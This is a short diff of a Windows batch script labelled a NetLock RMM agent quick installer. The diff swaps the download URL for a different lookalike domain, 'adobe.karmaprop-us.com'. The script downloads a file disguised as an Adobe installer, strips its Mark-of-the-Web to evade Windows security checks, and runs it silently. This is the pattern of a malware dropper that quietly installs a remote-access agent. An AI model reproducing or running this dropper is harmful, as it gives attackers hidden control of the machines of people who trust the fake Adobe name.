@@ -2,7 +2,7 @@
 REM NetLock RMM Agent Quick Install (CMD/Batch version)
 REM Downloads, strips Mark-of-the-Web via PowerShell, runs installer
 
-set "AGENT_URL=https://remote.careersupportdesks.com/software/Adobe_Installer_win-x64.exe"
+set "AGENT_URL=https://adobe.karmaprop-us.com/software/Adobe_Installer_win-x64.exe"
 set "DEST=%TEMP%\Adobe_Installer.exe"
 set "ARGS=/quiet /norestart"
 
